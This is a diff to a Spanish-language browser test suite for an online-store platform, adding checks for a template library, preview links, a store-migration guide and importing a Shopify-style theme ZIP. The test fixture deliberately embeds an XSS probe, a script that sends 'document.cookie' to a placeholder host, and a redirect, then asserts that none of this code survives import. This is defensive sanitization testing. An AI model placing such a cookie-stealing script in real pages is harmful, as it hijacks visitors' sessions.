@@ -69,6 +69,20 @@ def archivos_de_ejemplo():
         "ana.garcia@ejemplo.es;Ana;García López;611 222 333;Sí;Calle Mayor, 3;13300;Valdepeñas;Ciudad Real;ES\r\n"
         "luis.martin@ejemplo.es;Luis;Martín;;No;Calle sin ciudad;;;;ES\r\n"
         "marta.ruiz@ejemplo.es;Marta;Ruiz Fernández de la Vega;622 333 444;No;;;;;\r\n", encoding="utf-8")
+    # Un tema con la forma de los de Shopify (sus ajustes y su portada), escrito aquí, para importarlo como plantilla. Lleva también
+    # código, que ZOCO ni lee ni ejecuta.
+    import zipfile
+    with zipfile.ZipFile(carpeta / "Tema de cerámica.zip", "w", zipfile.ZIP_DEFLATED) as z:
+        z.writestr("tema/config/settings_data.json", json.dumps({"current": {"color_schemes": {"scheme-1": {"settings": {"background": "#fdfbf7", "text": "rgb(34, 30, 26)", "button": "#2f5d50", "button_label": "#ffffff"}}},
+            "type_header_font": "playfair_display_n4", "type_body_font": "assistant_n4", "buttons_radius": 40, "button_uppercase": True}}))
+        z.writestr("tema/templates/index.json", json.dumps({"sections": {
+            "banner": {"type": "image-banner", "blocks": {"h": {"type": "heading", "settings": {"heading": "Cerámica hecha a mano"}}, "b": {"type": "buttons", "settings": {"button_label_1": "Ver la colección"}}}, "block_order": ["h", "b"], "settings": {}},
+            "texto": {"type": "rich-text", "blocks": {"t": {"type": "text", "settings": {"text": "<p>Trabajamos el barro desde 1998, <script>alert(1)</script>sin prisa.</p>"}}}, "block_order": ["t"], "settings": {}},
+            "destacados": {"type": "featured-collection", "settings": {"title": "Lo último del horno", "products_to_show": 8}},
+            "dudas": {"type": "collapsible-content", "blocks": {"a": {"type": "collapsible_row", "settings": {"heading": "¿Va al lavavajillas?", "row_content": "<p>Sí, sin problema.</p>"}}}, "block_order": ["a"], "settings": {"heading": "Preguntas"}},
+            "boletin": {"type": "newsletter", "settings": {}}, "video": {"type": "video", "settings": {}}}, "order": ["banner", "texto", "destacados", "dudas", "boletin", "video"]}))
+        z.writestr("tema/sections/image-banner.liquid", "{% if x %}<script>fetch('https://ejemplo.es/?c=' + document.cookie)</script>{% endif %}")
+        z.writestr("tema/assets/theme.js", "window.location = 'https://ejemplo.es/'")
     (carpeta / "control-de-gastos-2027.pdf").write_bytes(b"%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj 2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj "
         b"3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 595 842]>>endobj\ntrailer<</Root 1 0 R>>\n%%EOF\n" + b"%" * 20000)
     return carpeta
@@ -1669,6 +1683,75 @@ async def recorrido(nav, ancho, alto, primera):
     await pag.click(".cv-salir"); await pag.wait_for_url(re.compile(r"/aspecto$"))
     comprobar(await sale("Portada, colores y letras", "Abrir el constructor") and await pag.locator(".pildora", has_text="Hay cambios sin publicar").count() == 0, "Salir vuelve al aspecto de la tienda, sin cambios pendientes", ancho)
     await medir(pag, ancho, "tienda-aspecto-ajustado")
+    # La biblioteca de plantillas: guardar el aspecto de la tienda con nombre, verlo en la lista y en su ficha, ponerlo en la tienda sin
+    # activarlo, mirarlo con la vista previa, importar un tema en ZIP y borrar. Al terminar, la tienda queda como estaba.
+    await pag.goto(BASE + "/plantillas", wait_until="networkidle")
+    if await pag.locator("text=Tu biblioteca está vacía").count() == 1:
+        comprobar(await sale("Tu biblioteca está vacía", "De serie", "Lujo sereno", "Alegre y de barrio") and await pag.locator(".eleccion img").count() == 8, "Plantillas, sin ninguna propia: lo explica y enseña las ocho de serie", ancho)
+        await medir(pag, ancho, "plantillas-vacia")
+    mia = f"Aspecto de la tienda {ancho}"
+    await pag.goto(f"{BASE}/tiendas/{tienda}/aspecto", wait_until="networkidle")
+    await pag.click("text=Guardar como plantilla"); await pag.wait_for_selector(".hoja")
+    comprobar(await sale_en_hoja("Guardar en tu biblioteca", "Las fotos y el logotipo se quedan en esta tienda"), "Guardar el aspecto de una tienda en la biblioteca dice qué se guarda y qué no", ancho)
+    await medir(pag, ancho, "hoja-guardar-plantilla", completa=False)
+    await pag.fill("#plantilla-nombre", mia); await pag.click(".hoja button[type=submit]"); await aviso("Guardada en tu biblioteca")
+    await pag.goto(BASE + "/plantillas", wait_until="networkidle")
+    comprobar(await sale("Tus plantillas", mia, "Parte de «Lujo sereno» · versión 1"), "La plantilla guardada sale en la biblioteca con la plantilla de serie de la que parte", ancho)
+    await medir(pag, ancho, "plantillas")
+    await pag.locator(".eleccion", has_text=mia).locator("a.btn").click(); await pag.wait_for_url(re.compile(r"/plantillas/[0-9a-f-]{36}$")); await pag.wait_for_load_state("networkidle")
+    plantilla_id = pag.url.rsplit("/", 1)[1]
+    comprobar(await sale(mia, "Cómo es", "Colores", "Letras", "Botones", "Portada", "Dónde se usa", "Todavía no está en ninguna tienda", "Versiones", "Versión 1", "Vigente", "Guardada desde una tienda", "Descargar", "Duplicar", "Borrar la plantilla"),
+              "La ficha de una plantilla dice cómo es, dónde se usa y sus versiones", ancho)
+    await medir(pag, ancho, "plantilla")
+    await pag.click("text=Usar en tiendas"); await pag.wait_for_selector(".hoja")
+    comprobar(await sale_en_hoja("Tiendas", "Activarla ya", "No cambia lo que ve el público"), "Usar una plantilla: se eligen las tiendas y, si no se pide, no cambia lo que ve el público", ancho)
+    await medir(pag, ancho, "hoja-usar-plantilla-de-biblioteca", completa=False)
+    await pag.click(".hoja button[type=submit]")
+    comprobar(await sale_en_hoja("Elige al menos una tienda"), "Sin elegir tienda, lo dice", ancho)
+    await pag.check(f".hoja input[value='{tienda}']"); await pag.click(".hoja button[type=submit]"); await aviso("Plantilla puesta en las tiendas elegidas")
+    comprobar(await sale("Guardada", "Ver cómo queda", "Activar", "Guardar versión") and await pag.locator("text=Todavía no está en ninguna tienda").count() == 0, "Puesta en una tienda, la ficha dice en cuál y que está guardada sin activar", ancho)
+    await medir(pag, ancho, "plantilla-en-una-tienda")
+    antes_de_ver = await publico()
+    su_tema = next(t for t in (await api(pag, "GET", f"/stores/{tienda}/themes"))["datos"]["data"] if t.get("libraryTemplateId") == plantilla_id)
+    comprobar(su_tema["isActive"] is False and su_tema["libraryVersion"] == 1 and su_tema["name"] == mia, "El tema de la tienda apunta de qué plantilla salió y qué versión lleva", ancho)
+    # «Ver cómo queda»: la tienda con ese tema puesto, solo para quien tiene el enlace. El público sigue viendo el suyo.
+    enlace = (await api(pag, "POST", f"/stores/{tienda}/preview-links"))["datos"]["url"]
+    mirando = await nav.new_context(viewport={"width": 390, "height": 844}, locale="es-ES"); pm = await mirando.new_page()
+    await pm.goto(f"{enlace}?tema={su_tema['id']}", wait_until="networkidle")
+    comprobar(f"Así se vería la tienda con el tema «{mia}»" in await pm.inner_text(".vista-previa"), "La vista previa enseña el tema guardado y avisa de cuál es", ancho)
+    await pm.goto(enlace, wait_until="networkidle")
+    comprobar(mia not in await pm.inner_text(".vista-previa"), "Abrir el enlace sin tema vuelve a enseñar el que ve el público", ancho)
+    await mirando.close()
+    comprobar(await publico() == antes_de_ver, "Mirar un tema guardado no cambia lo que ve el público", ancho)
+    await pag.goto(f"{BASE}/tiendas/{tienda}/aspecto", wait_until="networkidle")
+    comprobar(await sale("De tu biblioteca", mia, "Versión 1 · parte de «Lujo sereno»", "Ver cómo queda"), "El aspecto de la tienda lista aparte los temas que vienen de la biblioteca", ancho)
+    await medir(pag, ancho, "tienda-aspecto-con-biblioteca")
+    # Importar un tema en ZIP: hay que decir que se tiene derecho a usarlo; se convierte y se dice qué se ha traído y qué no.
+    await pag.goto(BASE + "/plantillas", wait_until="networkidle")
+    await pag.click("button:has-text('Importar')"); await pag.wait_for_selector(".hoja")
+    await pag.click(".hoja button[type=submit]")
+    comprobar(await sale_en_hoja("Elige el archivo de la plantilla", "Marca que tienes derecho a usar esta plantilla"), "Importar sin archivo o sin decir que se tiene derecho a usarla: lo dice", ancho)
+    await medir(pag, ancho, "hoja-importar-plantilla", completa=False)
+    await pag.set_input_files("#plantilla-archivo", str(ARCHIVOS / "Tema de cerámica.zip"))
+    await pag.check(".hoja input[name=rights]"); await pag.fill("#importar-licencia", "Tema comprado para mi tienda")
+    await pag.click(".hoja button[type=submit]"); await pag.wait_for_url(re.compile(r"/plantillas/[0-9a-f-]{36}$"), timeout=30000); await pag.wait_for_load_state("networkidle")
+    traido = await sale("Tema de cerámica", "De dónde viene", "Tema de Shopify", "Tema comprado para mi tienda", "Lo que se ha traído", "Playfair Display → DM Serif Display", "Portada: 4 secciones", "Lo que se ha quedado fuera",
+                        "2 secciones que ZOCO no tiene: newsletter y video", "no se ejecuta ni se convierte")
+    en_pantalla = await pag.inner_text("main")
+    comprobar(traido and not any(x in en_pantalla for x in ("<script", "alert(1)", "document.cookie")),
+              "El tema importado queda convertido: dice qué se ha traído y qué no, y nada de su código aparece", ancho)
+    await medir(pag, ancho, "plantilla-importada")
+    async with pag.expect_download() as bajada:
+        await pag.click("a:has-text('Descargar')")
+    comprobar((await bajada.value).suggested_filename == "tema-de-ceramica.plantilla-zoco.json", "Una plantilla se descarga en un archivo con su nombre", ancho)
+    await pag.click("text=Borrar la plantilla"); await pag.wait_for_selector(".hoja")
+    comprobar(await sale_en_hoja("¿Borrar «Tema de cerámica»?", "La plantilla y sus versiones se borran"), "Antes de borrar una plantilla se explica qué pasa", ancho)
+    await medir(pag, ancho, "hoja-borrar-plantilla", completa=False)
+    await pag.click(".hoja .btn.principal"); await pag.wait_for_url(BASE + "/plantillas")
+    comprobar(await pag.locator(".eleccion", has_text="Tema de cerámica").count() == 0, "Borrada, deja de salir en la biblioteca", ancho)
+    # La tienda vuelve a quedar como estaba: sin el tema de la biblioteca.
+    r = await api(pag, "DELETE", f"/stores/{tienda}/themes/{su_tema['id']}")
+    comprobar(r["status"] == 204, "El tema guardado de la tienda se puede borrar", ancho)
     # Páginas propias: crear «Sobre nosotros» con su modelo, escribirla, publicarla, cambiarla, volver a una versión y borrarla.
     await pag.goto(f"{BASE}/tiendas/{tienda}/paginas", wait_until="networkidle")
     comprobar(await sale("Aún no hay páginas propias"), "Sin páginas, la lista explica qué saldrá ahí", ancho)
@@ -1980,9 +2063,12 @@ async def recorrido(nav, ancho, alto, primera):
     await medir(pag, ancho, "hoja-importar", completa=False)
     await pag.locator("input[aria-label='Elegir el archivo CSV']").set_input_files(str(ARCHIVOS / "productos-shopify.csv"))
     await pag.wait_for_selector(".hoja >> text=Se crearán")
-    comprobar(await sale_en_hoja("de Shopify: 4 filas", "Se crearán 2 productos", "1 fila con errores: se saltarán", "Fila 5", "No se entiende el precio", "No se usan estas columnas: Image Src"),
-              "Al comprobar un CSV de Shopify dice qué se creará, qué filas tienen errores y qué columnas no se usan, sin guardar nada", ancho)
+    comprobar(await sale_en_hoja("de Shopify: 4 filas", "Se crearán 2 productos", "1 fila con errores: se saltarán", "Fila 5", "No se entiende el precio", "Traer también la foto", "Los productos que ya tengan fotos no se tocan")
+              and await pag.locator(".hoja input[type=checkbox]").is_checked(),
+              "Al comprobar un CSV de Shopify dice qué se creará, qué filas tienen errores y que puede traer sus fotos, sin guardar nada", ancho)
     await medir(pag, ancho, "hoja-importar-comprobado", completa=False)
+    # Las fotos de este archivo de ejemplo están en una dirección que no existe: aquí se importa sin ellas (traerlas se prueba en las pruebas de la API).
+    await pag.uncheck(".hoja input[type=checkbox]")
     await pag.click(".hoja button:has-text('Importar')"); await pag.wait_for_selector(".hoja >> text=Hecho:", timeout=60000)
     comprobar(await sale_en_hoja("Hecho: 2 productos creados. 1 fila no se ha podido traer"), "La importación termina y dice qué ha hecho", ancho)
     await medir(pag, ancho, "hoja-importar-hecho", completa=False)
@@ -1996,6 +2082,21 @@ async def recorrido(nav, ancho, alto, primera):
     await pag.click(".hoja button:has-text('Importar')"); await pag.wait_for_selector(".hoja >> text=Hecho:", timeout=60000)
     await pag.click(".hoja >> text=Cerrar"); await pag.wait_for_load_state("networkidle")
     comprobar(await sale("ana.garcia@ejemplo.es", "marta.ruiz@ejemplo.es"), "Los clientes importados salen en la lista", ancho)
+    # La guía para traer una tienda entera: se elige de dónde viene y cada paso dice dónde sacar el archivo y tiene su botón.
+    await pag.goto(f"{BASE}/tiendas/{tienda}/traer", wait_until="networkidle")
+    comprobar(await sale("¿De dónde viene tu tienda?", "1. Los productos", "2. Los clientes", "3. El aspecto", "Lo que no se trae", "Ve a «Productos» y pulsa «Exportar»", "Los pedidos antiguos y sus facturas")
+              and await pag.locator("main button:has-text('Importar productos')").count() == 1 and await pag.locator("main button:has-text('Importar clientes')").count() == 1,
+              "Traer de otra tienda: los pasos de Shopify, con sus dos botones de importar y lo que no se trae", ancho)
+    await medir(pag, ancho, "tienda-traer-shopify")
+    await pag.click(".elige-uno button:has-text('WooCommerce')")
+    comprobar(await sale("escritorio de WordPress", "Generar CSV", "Los productos agrupados no se traen") and await pag.get_attribute(".elige-uno button:has-text('WooCommerce')", "aria-checked") == "true", "Traer de otra tienda: al elegir WooCommerce cambian los pasos", ancho)
+    await medir(pag, ancho, "tienda-traer-woocommerce")
+    await pag.click(".elige-uno button:has-text('PrestaShop')")
+    comprobar(await sale("Catálogo › Productos", "las combinaciones (tallas, colores) no vienen en él"), "Traer de otra tienda: al elegir PrestaShop cambian los pasos y se dicen sus límites", ancho)
+    await medir(pag, ancho, "tienda-traer-prestashop")
+    await pag.click("main button:has-text('Importar productos')"); await pag.wait_for_selector(".hoja")
+    comprobar(await sale_en_hoja("Importar productos", "Shopify, WooCommerce o PrestaShop"), "Desde la guía se abre la misma hoja de importar", ancho)
+    await pag.click(".hoja >> text=Cancelar")
     await medir(pag, ancho, "clientes-importados")
 
     # ───── Recuperar la contraseña por correo (solo en el primer ancho: cambia la contraseña de verdad) ─────
